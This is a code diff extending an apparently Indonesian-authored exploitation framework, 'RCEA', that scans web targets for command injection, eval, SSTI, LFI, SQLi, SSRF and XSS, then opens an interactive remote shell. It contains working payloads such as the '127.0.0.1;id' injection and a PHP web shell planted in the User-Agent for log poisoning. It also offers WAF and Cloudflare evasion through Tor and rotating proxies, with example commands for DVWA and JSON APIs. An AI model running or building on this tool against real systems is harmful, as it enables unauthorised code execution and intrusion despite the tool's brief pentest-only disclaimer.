@@ -75,6 +75,10 @@ class Config:
     rate_limit_per_sec: float = 0.0
     verbose: bool = False
     plugin: Optional[str] = None
+    method: str = "GET"
+    extra_fields: Dict[str, str] = field(default_factory=dict)
+    json_body: Optional[str] = None
+    content_type: Optional[str] = None
     max_retries: int = 4
     max_backoff: float = 60.0
     adaptive_rate: bool = True
@@ -753,7 +757,38 @@ class BasePlugin:
 
     def exploit(self, finding: Finding, cmd: str) -> str:
         raise NotImplementedError
-      
+
+    def _send(self, url: str, param: str, payload: str,
+            extra_headers: Optional[Dict[str, str]] = None,
+            extra_params: Optional[Dict[str, str]] = None) -> requests.Response:
+      """Send payload via configured method (GET/POST/PUT/PATCH/DELETE)."""
+      headers = dict(extra_headers or {})
+      if CONFIG.content_type:
+          headers["Content-Type"] = CONFIG.content_type
+  
+      method = CONFIG.method.upper()
+      extras = dict(CONFIG.extra_fields)
+      if extra_params:
+          extras.update(extra_params)
+  
+      if method == "GET":
+          params = {param: payload, **extras}
+          return self.http.request("GET", url, params=params, headers=headers)
+  
+      # POST / PUT / PATCH / DELETE
+      if CONFIG.json_body:
+          try:
+              body = json.loads(CONFIG.json_body)
+          except json.JSONDecodeError:
+              body = {}
+          body[param] = payload
+          headers.setdefault("Content-Type", "application/json")
+          return self.http.request(method, url, json=body, headers=headers)
+  
+      # form-urlencoded mode
+      data = {param: payload, **extras}
+      return self.http.request(method, url, data=data, headers=headers)
+        
 # ============================================================================
 # PLUGIN: CMD INJECTION (GET / POST / HEADER / COOKIE)
 # ============================================================================
@@ -778,7 +813,7 @@ class CmdInjectionPlugin(BasePlugin):
             url = base + ep
             for param in self.PARAMS:
                 try:
-                    r = self.http.request("GET", url, params={param: "127.0.0.1;id"})
+                    r = self._send(url, param, "127.0.0.1;id")
                     if HttpClient.is_blocked(r):
                         continue
                     txt = self._strip_html(r.text)
@@ -798,13 +833,30 @@ class CmdInjectionPlugin(BasePlugin):
                 except requests.RequestException:
                     pass
         return findings
+      
+    def detect_url(self, url: str, param: str = "host") -> List[Finding]:
+        """Scan satu URL spesifik — pakai --method + --param dari CLI."""
+        findings = []
+        try:
+            r = self._send(url, param, "127.0.0.1;id")
+            if HttpClient.is_blocked(r):
+                return findings
+            txt = self._strip_html(r.text)
+            if "uid=" in txt and "gid=" in txt:
+                findings.append(Finding(
+                    target=url, endpoint=url,
+                    vector="cmd_ping_get", param=param,
+                    payload="127.0.0.1;id", evidence=txt[:300],
+                ))
+        except requests.RequestException:
+            pass
+        return findings
 
     def exploit(self, finding: Finding, cmd: str) -> str:
         cmd = Payloads.evade(cmd, CONFIG.evasion)
         try:
-            if finding.vector == "cmd_ping_get":
-                r = self.http.request("GET", finding.endpoint,
-                                      params={finding.param: f"127.0.0.1;{cmd}"})
+            if finding.vector in ("cmd_ping_get", "cmd_ping_post", "cmd_ping_put", "cmd_ping_patch", "cmd_ping_delete"):
+                r = self._send(finding.endpoint, finding.param, f"127.0.0.1;{cmd}")
                 return self._strip_html(r.text)
             if finding.vector == "cmd_ping_post":
                 r = self.http.request("POST", finding.endpoint,
@@ -846,7 +898,7 @@ class EvalPlugin(BasePlugin):
             url = base + ep
             for param in self.PARAMS:
                 try:
-                    r = self.http.request("GET", url, params={param: "1+1"})
+                    r = self._send(url, param, "1+1")
                     if HttpClient.is_blocked(r):
                         continue
                     txt = self._strip_html(r.text)
@@ -864,8 +916,7 @@ class EvalPlugin(BasePlugin):
         for lang, data in Payloads.EVAL.items():
             payload = data["exec"].format(cmd=cmd)
             try:
-                r = self.http.request("GET", finding.endpoint,
-                                      params={finding.param: payload})
+                r = self._send(finding.endpoint, finding.param, payload)
                 txt = self._strip_html(r.text)
                 low = txt.lower()
                 if txt and "<html" not in low and "<!doctype" not in low:
@@ -899,7 +950,7 @@ class SSTIPlugin(BasePlugin):
             for param in self.PARAMS:
                 for engine, probe in Payloads.SSTI.items():
                     try:
-                        r = self.http.request("GET", url, params={param: probe["probe"]})
+                        r = self._send(url, param, probe["probe"])
                         if HttpClient.is_blocked(r):
                            continue
                         txt = self._strip_html(r.text)
@@ -920,8 +971,7 @@ class SSTIPlugin(BasePlugin):
             return "[unknown ssti engine]"
         payload = Payloads.SSTI[engine]["exec"].format(cmd=cmd)
         try:
-            r = self.http.request("GET", finding.endpoint,
-                                  params={finding.param: payload})
+            r = self._send(finding.endpoint, finding.param, payload)
             return self._strip_html(r.text)
         except requests.RequestException as e:
             return f"[err] {e}"
@@ -951,7 +1001,7 @@ class LFIPlugin(BasePlugin):
             for param in self.PARAMS:
                 for payload in Payloads.LFI["linux"]:
                     try:
-                        r = self.http.request("GET", url, params={param: payload})
+                        r = self._send(url, param, payload)
                         if HttpClient.is_blocked(r):
                            continue
                         txt = self._strip_html(r.text)
@@ -968,14 +1018,13 @@ class LFIPlugin(BasePlugin):
 
     def exploit(self, finding: Finding, cmd: str) -> str:
         try:
-            self.http.request("GET", finding.endpoint,
-                              headers={"User-Agent": f"<?php system($_GET['c']); ?> {cmd}"})
+            self.http.request("GET", finding.endpoint, headers={"User-Agent": f"<?php system($_GET['c']); ?> {cmd}"})
         except requests.RequestException:
             pass
         for log in Payloads.LFI["log_poison_locations"]:
             try:
-                r = self.http.request("GET", finding.endpoint,
-                                      params={finding.param: log, "c": cmd})
+                r = self._send(finding.endpoint, finding.param, log,
+                               extra_params={"c": cmd})
                 txt = self._strip_html(r.text)
                 if txt and "root:" not in txt:
                     return txt
@@ -1008,10 +1057,10 @@ class SQLiPlugin(BasePlugin):
             for param in self.PARAMS:
                 for db, data in Payloads.SQLI.items():
                     try:
-                        r_true = self.http.request("GET", url, params={param: data["probe"]})
-                        r_false = self.http.request("GET", url, params={param: data["probe_false"]})
+                        r_true = self._send(url, param, data["probe"])
+                        r_false = self._send(url, param, data["probe_false"])
                         if HttpClient.is_blocked(r_true) or HttpClient.is_blocked(r_false):
-                           continue
+                            continue
                         t_true = self._strip_html(r_true.text)
                         t_false = self._strip_html(r_false.text)
                         if t_true != t_false and len(t_true) != len(t_false):
@@ -1032,7 +1081,7 @@ class SQLiPlugin(BasePlugin):
         if not payload:
             return "[sqli: no rce payload]"
         try:
-            r = self.http.request("GET", finding.endpoint, params={finding.param: payload})
+            r = self._send(finding.endpoint, finding.param, payload)
             return self._strip_html(r.text)
         except requests.RequestException as e:
             return f"[err] {e}"
@@ -1081,7 +1130,7 @@ class SSRFPlugin(BasePlugin):
                     marker = f"rcea-{rand_str(6)}"
                     oob_url = f"http://{CONFIG.oob_host}/{marker}"
                     try:
-                        r = self.http.request("GET", url, params={param: oob_url})
+                        r = self._send(url, param, oob_url)
                         if HttpClient.is_blocked(r):
                            continue
                         txt = self._strip_html(r.text)
@@ -1098,7 +1147,7 @@ class SSRFPlugin(BasePlugin):
                 # 2) internal probe (file read / metadata / loopback)
                 for probe, label in self.INTERNAL_PROBES:
                     try:
-                        r = self.http.request("GET", url, params={param: probe})
+                        r = self._send(url, param, probe)
                         txt = self._strip_html(r.text)
                         low = txt.lower()
                         # tanda-tanda sukses SSRF
@@ -1146,7 +1195,7 @@ class SSRFPlugin(BasePlugin):
     def exploit(self, finding: Finding, cmd: str) -> str:
         # cmd di sini dianggap URL / payload SSRF (bukan shell command)
         try:
-            r = self.http.request("GET", finding.endpoint, params={finding.param: cmd})
+            r = self._send(finding.endpoint, finding.param, cmd)
             return self._strip_html(r.text)
         except requests.RequestException as e:
             return f"[err] {e}"
@@ -1292,9 +1341,9 @@ class XSSPlugin(BasePlugin):
             for param in self.PARAMS:
                 for payload, marker in self.PAYLOADS:
                     try:
-                        r = self.http.request("GET", url, params={param: payload})
+                        r = self._send(url, param, payload)
                         if HttpClient.is_blocked(r):
-                           continue
+                            continue
                         raw = r.text or ""
                         # cek refleksi mentah
                         if marker in raw:
@@ -1313,7 +1362,13 @@ class XSSPlugin(BasePlugin):
             url = base + ep
             for param in self.PARAMS:
                 try:
-                    r = self.http.request("POST", url, data={param: "<script>alert(1)</script>"})
+                    # POST reflection — paksa method POST lewat _send? 
+                    # _send pakai CONFIG.method, jadi kalau user --method GET, ini GET.
+                    # Solusi: pakai http.request langsung dengan POST (khusus XSS POST)
+                    r = self.http.request("POST", url,
+                                          data={param: "<script>alert(1)</script>"})
+                    if HttpClient.is_blocked(r):
+                        continue
                     if "<script>alert(1)</script>" in (r.text or ""):
                         findings.append(Finding(
                             target=target, endpoint=url,
@@ -1329,7 +1384,7 @@ class XSSPlugin(BasePlugin):
     def exploit(self, finding: Finding, cmd: str) -> str:
         # cmd = payload XSS yang mau di-reflect (bukan shell command)
         try:
-            r = self.http.request("GET", finding.endpoint, params={finding.param: cmd})
+            r = self._send(finding.endpoint, finding.param, cmd)
             raw = r.text or ""
             # tandai apakah payload ter-reflect mentah
             if cmd in raw:
@@ -1596,7 +1651,8 @@ def is_alive(base_url: str, timeout: Optional[float] = None) -> Tuple[bool, str]
         return False, f"Request error: {e}"
 
 
-def scan_target(target: str, plugin_names: Optional[List[str]] = None) -> List[Finding]:
+def scan_target(target: str, plugin_names: Optional[List[str]] = None,
+                param: str = "host") -> List[Finding]:
     http = HttpClient()
     verifier = Verifier(http)
 
@@ -1627,7 +1683,10 @@ def scan_target(target: str, plugin_names: Optional[List[str]] = None) -> List[F
         task = prog.add_task(f"[yellow]Scanning {target}...", total=len(plugins_to_run))
         for plugin in plugins_to_run:
             try:
-                findings = plugin.detect(target)
+                if param and param != "host" and hasattr(plugin, "detect_url"):
+                    findings = plugin.detect_url(target, param)
+                else:
+                    findings = plugin.detect(target)
                 for f in findings:
                     all_findings.append(f)
                     REPORTER.add(f)
@@ -1656,33 +1715,45 @@ def scan_multi(targets: List[str], plugin_names: Optional[List[str]] = None):
 # INTERACTIVE MODE
 # ============================================================================
 
+
 def run_target_flow(url: str, endpoint: Optional[str] = None,
-                    param: str = "host", wordlist: Optional[str] = None):
+                    param: str = "host", wordlist: Optional[str] = None,
+                    plugin: Optional[str] = None):
     """Single-target flow: alive check → scan → shell."""
     alive, reason = is_alive(url)
     if not alive:
-          console.print(Panel.fit(
-              f"[bold red]Target not alive[/bold red]\n"
-              f"[yellow]URL   :[/yellow] {url}\n"
-              f"[yellow]Reason:[/yellow] {reason}",
-              border_style="red"
-          ))
-          return False
-      
-    if "blocked" in reason.lower():
-          console.print(Panel.fit(
-              f"[bold yellow]⚠ Target alive but WAF/CF blocked[/bold yellow]\n"
-              f"[yellow]URL   :[/yellow] {url}\n"
-              f"[yellow]Reason:[/yellow] {reason}\n"
-              f"[dim]Tips: pakai --evasion stealth, --cookie cf_clearance=..., "
-              f"atau --proxy-file.[/dim]",
-              border_style="yellow"
-          ))
-          # tetap lanjut scan (block detection di plugin akan filter)
-    else:
-          console.print(f"[green][+] Target alive: {url} ({reason})[/green]")
+        console.print(Panel.fit(
+            f"[bold red]Target not alive[/bold red]\n"
+            f"[yellow]URL   :[/yellow] {url}\n"
+            f"[yellow]Reason:[/yellow] {reason}",
+            border_style="red"
+        ))
+        return False
 
-    findings = scan_target(url)
+    if "blocked" in reason.lower():
+        console.print(Panel.fit(
+            f"[bold yellow]⚠ Target alive but WAF/CF blocked[/bold yellow]\n"
+            f"[yellow]URL   :[/yellow] {url}\n"
+            f"[yellow]Reason:[/yellow] {reason}\n"
+            f"[dim]Tips: pakai --evasion stealth, --cookie cf_clearance=..., "
+            f"atau --proxy-file.[/dim]",
+            border_style="yellow"
+        ))
+        # tetap lanjut scan (block detection di plugin akan filter)
+    else:
+        console.print(f"[green][+] Target alive: {url} ({reason})[/green]")
+
+    # forward plugin + param + endpoint ke scan
+    plugin_names = [plugin] if plugin else None
+
+    if endpoint:
+        # endpoint override: scan URL ini langsung, tanpa loop ENDPOINTS plugin
+        full_url = url.rstrip("/") + "/" + endpoint.lstrip("/")
+        console.print(f"[green][+] Endpoint override: {full_url}[/green]")
+        findings = scan_single_endpoint(full_url, param, plugin_names)
+    else:
+        findings = scan_target(url, plugin_names=plugin_names, param=param)
+
     if not findings:
         console.print("[yellow][!] No findings.[/yellow]")
         return True
@@ -1693,15 +1764,15 @@ def run_target_flow(url: str, endpoint: Optional[str] = None,
     f = findings[0]
     # map vector prefix → plugin
     prefix_map = {
-      "cmd_ping": CmdInjectionPlugin,
-      "eval": EvalPlugin,
-      "ssti": SSTIPlugin,
-      "lfi": LFIPlugin,
-      "sqli": SQLiPlugin,
-      "deser": DeserPlugin,
-      "ssrf": SSRFPlugin,
-      "xxe": XXEPlugin,
-      "xss": XSSPlugin,
+        "cmd_ping": CmdInjectionPlugin,
+        "eval": EvalPlugin,
+        "ssti": SSTIPlugin,
+        "lfi": LFIPlugin,
+        "sqli": SQLiPlugin,
+        "deser": DeserPlugin,
+        "ssrf": SSRFPlugin,
+        "xxe": XXEPlugin,
+        "xss": XSSPlugin,
     }
     plugin_cls = None
     for prefix, cls in prefix_map.items():
@@ -1711,13 +1782,48 @@ def run_target_flow(url: str, endpoint: Optional[str] = None,
     if not plugin_cls:
         console.print(f"[red][!] No plugin matching vector: {f.vector}[/red]")
         return True
-
     http = HttpClient()
     verifier = Verifier(http)
-    plugin = plugin_cls(http, verifier)
-    Shell(plugin, f).run()
+    plugin_inst = plugin_cls(http, verifier)
+    Shell(plugin_inst, f).run()
     return True
 
+def scan_single_endpoint(url: str, param: str,
+                         plugin_names: Optional[List[str]] = None) -> List[Finding]:
+    """Scan satu endpoint spesifik — tanpa loop ENDPOINTS plugin."""
+    http = HttpClient()
+    verifier = Verifier(http)
+    findings: List[Finding] = []
+
+    plugins_to_run = []
+    for P in PLUGINS:
+        if plugin_names and P.name not in plugin_names:
+            continue
+        plugins_to_run.append(P(http, verifier))
+
+    with Progress(
+        SpinnerColumn(),
+        TextColumn("[progress.description]{task.description}"),
+        transient=True,
+    ) as prog:
+        task = prog.add_task(f"[yellow]Scanning {url}...", total=len(plugins_to_run))
+        for plugin in plugins_to_run:
+            try:
+                # paksa plugin scan URL ini, bukan ENDPOINTS
+                if hasattr(plugin, "detect_url"):
+                    fs = plugin.detect_url(url, param)
+                else:
+                    fs = plugin.detect(url)
+                for f in fs:
+                    findings.append(f)
+                    REPORTER.add(f)
+                    if STATE_DB:
+                        STATE_DB.add_finding(f)
+            except Exception as e:
+                LOG.log("ERROR", f"plugin {plugin.name}: {e}")
+            prog.update(task, advance=1)
+
+    return findings
 
 def interactive_mode():
     console.print(Panel.fit(
@@ -1796,6 +1902,10 @@ def parse_args():
     parser.add_argument("--resume", action="store_true", help="Resume from state DB")
     parser.add_argument("--max-output-bytes", type=int, default=200_000)
     parser.add_argument("--follow-redirects", action="store_true")
+    parser.add_argument("--method", choices=["GET", "POST", "PUT", "PATCH", "DELETE"], default="GET", help="HTTP method for plugin detect/exploit")
+    parser.add_argument("--extra-field", action="append", default=[], help="Extra form field (k=v), repeatable (e.g. Submit=Submit)")
+    parser.add_argument("--json-body", help="JSON body for POST/PUT/PATCH (overrides --extra-field)")
+    parser.add_argument("--content-type", help="Override Content-Type header")
     parser.add_argument("--verbose", "-v", action="store_true", help="Print each HTTP request")
     parser.add_argument("--max-retries", type=int, default=4, help="Retry attempts on WAF block (default: 4)")
     parser.add_argument("--max-backoff", type=float, default=60.0, help="Max backoff seconds (default: 60)")
@@ -1827,6 +1937,14 @@ def apply_config(args):
     CONFIG.follow_redirects = args.follow_redirects
     CONFIG.verbose = args.verbose
     CONFIG.plugin = getattr(args, "plugin", None)
+    CONFIG.method = args.method
+    CONFIG.extra_fields = {}
+    for ef in args.extra_field:
+        if "=" in ef:
+            k, v = ef.split("=", 1)
+            CONFIG.extra_fields[k.strip()] = v.strip()
+    CONFIG.json_body = args.json_body
+    CONFIG.content_type = args.content_type
     CONFIG.max_retries = args.max_retries
     CONFIG.max_backoff = args.max_backoff
     CONFIG.adaptive_rate = not args.no_adaptive
@@ -1854,13 +1972,16 @@ def banner():
     ))
 
 def print_help():
+    from rich import box
+
     console.print(Panel.fit(
         f"[bold cyan]RCEA v{VERSION} — Remote Code Execution Anything[/bold cyan]\n"
         f"[dim]Wolfmask Security Team — Authorized pentest / lab / CTF only[/dim]",
         border_style="cyan"
     ))
 
-    t = Table(title="Built-in Plugins", show_header=True, header_style="bold magenta")
+    t = Table(title="Built-in Plugins", box=box.SIMPLE,
+              show_header=True, header_style="bold magenta")
     t.add_column("Plugin", style="cyan", width=10)
     t.add_column("Vector", style="yellow", width=20)
     t.add_column("Description", style="white")
@@ -1878,26 +1999,51 @@ def print_help():
         t.add_row(name, vec, desc)
     console.print(t)
 
-    t2 = Table(title="Common Flags", show_header=True, header_style="bold magenta")
+    t2 = Table(title="Common Flags", box=box.SIMPLE,
+               show_header=True, header_style="bold magenta")
     t2.add_column("Flag", style="cyan", width=32)
     t2.add_column("Description", style="white")
+
+    def section(name):
+        t2.add_row(f"[bold yellow]── {name} ──[/bold yellow]", "")
+
+    section("Target")
     for flag, desc in [
         ("-u, --url <URL>",              "Target URL (single target)"),
         ("-l, --targets-file <FILE>",    "Multi-target dari file (1 URL/baris)"),
         ("--int, --interactive",         "Mode interaktif (input URL manual)"),
-        ("--plugin <NAME>",              "Paksa plugin tertentu (lihat tabel atas)"),
+    ]:
+        t2.add_row(flag, desc)
+
+    section("Scanning")
+    for flag, desc in [
+        ("--plugin <NAME>",              "Paksa plugin tertentu"),
         ("--plugins <LIST>",             "Comma-separated plugin list"),
         ("-e, --endpoint <PATH>",        "Endpoint spesifik (mis. /ping)"),
-        ("-p, --param <NAME>",           "Parameter GET (default: host)"),
+        ("-p, --param <NAME>",           "Parameter yang di-inject (default: host)"),
         ("--ewf, --end-wordlist-file",   "Wordlist endpoint file"),
+        ("--threads <N>",                "Parallel target (default: 1)"),
+        ("--timeout <SEC>",              "HTTP timeout (default: 8)"),
+    ]:
+        t2.add_row(flag, desc)
+
+    section("Request")
+    for flag, desc in [
+        ("--method <METHOD>",            "GET | POST | PUT | PATCH | DELETE (default: GET)"),
+        ("--extra-field <k=v>",          "Extra form field, repeatable (e.g. Submit=Submit)"),
+        ("--json-body <JSON>",           "JSON body for POST/PUT/PATCH (overrides form)"),
+        ("--content-type <CT>",          "Override Content-Type header"),
+    ]:
+        t2.add_row(flag, desc)
+
+    section("Network / WAF")
+    for flag, desc in [
         ("--proxy <URL>",                "HTTP/SOCKS proxy"),
         ("--tor",                        "Pakai Tor (socks5h://127.0.0.1:9050)"),
         ("--proxy-file <FILE>",          "File with proxy list (1 per line)"),
         ("--delay <SEC>",                "Delay antar request"),
         ("--rate-limit <N>",             "Limit request/detik"),
         ("--no-adaptive",                "Disable adaptive rate limiting"),
-        ("--threads <N>",                "Parallel target (default: 1)"),
-        ("--timeout <SEC>",              "HTTP timeout (default: 8)"),
         ("--max-retries <N>",            "Retry attempts on WAF block (default: 4)"),
         ("--max-backoff <SEC>",          "Max backoff seconds (default: 60)"),
         ("--evasion <PROFILE>",          "stealth | balanced | aggressive"),
@@ -1905,6 +2051,12 @@ def print_help():
         ("--user-agent <UA>",            "Custom User-Agent"),
         ("--header <K: V>",              "Custom header (repeatable)"),
         ("--cookie <k=v>",               "Cookie (repeatable)"),
+        ("--follow-redirects",           "Ikuti redirect"),
+    ]:
+        t2.add_row(flag, desc)
+
+    section("Output / State")
+    for flag, desc in [
         ("--log <FILE>",                 "Log file"),
         ("--output-json <FILE>",         "JSON report"),
         ("--output-csv <FILE>",          "CSV report"),
@@ -1912,16 +2064,21 @@ def print_help():
         ("--db <FILE>",                  "SQLite state DB (resume support)"),
         ("--resume",                     "Resume dari state DB"),
         ("--max-output-bytes <N>",       "Batas output shell (default: 200000)"),
-        ("--follow-redirects",           "Ikuti redirect"),
+    ]:
+        t2.add_row(flag, desc)
+
+    section("Misc")
+    for flag, desc in [
         ("--list-plugins",               "List available plugins and exit"),
         ("-v, --verbose",                "Print tiap HTTP request"),
         ("--version",                    "Tampilkan versi"),
         ("-h, --help",                   "Tampilkan help ini"),
     ]:
         t2.add_row(flag, desc)
+
     console.print(t2)
 
-    console.print(Panel.fit(
+    console.print(Panel(
         "[bold green]Quick Examples[/bold green]\n"
         "[cyan]# scan single target, semua plugin[/cyan]\n"
         "python rcea.py -u http://127.0.0.1:5000\n\n"
@@ -1937,15 +2094,29 @@ def print_help():
         "python rcea.py -u http://target --plugin xxe\n\n"
         "[cyan]# XSS reflected[/cyan]\n"
         "python rcea.py -u http://target --plugin xss -v\n\n"
+        "[cyan]# DVWA command injection (POST form)[/cyan]\n"
+        "python rcea.py -u http://dvwa.local/vulnerabilities/exec/ \\\n"
+        "  --plugin cmdinj --method POST --param ip \\\n"
+        "  --extra-field Submit=Submit -v\n\n"
+        "[cyan]# API JSON command injection[/cyan]\n"
+        "python rcea.py -u http://api.local/api/exec \\\n"
+        "  --plugin cmdinj --method POST --param cmd \\\n"
+        "  --json-body '{\"host\":\"x\",\"cmd\":\"y\"}' -v\n\n"
         "[cyan]# bypass WAF / Cloudflare[/cyan]\n"
         "python rcea.py -u https://target.com --evasion stealth --max-retries 6\n\n"
         "[cyan]# manual cf_clearance + proxy rotasi[/cyan]\n"
         "python rcea.py -u https://target.com \\\n"
         "  --cookie cf_clearance=xxx --user-agent 'Mozilla/5.0 ...' \\\n"
         "  --proxy-file proxies.txt --evasion stealth",
-        border_style="green"
+        border_style="green",
+        expand=False,
     ))
 
+    console.print(Panel.fit(
+        "[bold red]⚠ Authorized pentest only[/bold red]\n"
+        "[dim]Penggunaan tanpa izin tertulis = ilegal. Penulis tidak bertanggung jawab.[/dim]",
+        border_style="red"
+    ))
 
 def list_plugins():
     """Short plugin list — untuk --list-plugins."""
@@ -1999,8 +2170,9 @@ def main():
     if args.interactive:
         interactive_mode()
     elif args.url:
-        run_target_flow(args.url, endpoint=args.endpoint,
-                        param=args.param, wordlist=args.wordlist)
+      run_target_flow(args.url, endpoint=args.endpoint,
+                      param=args.param, wordlist=args.wordlist,
+                      plugin=getattr(args, "plugin", None))
     elif args.targets_file:
         targets = [
             l.strip() for l in open(args.targets_file, encoding="utf-8")
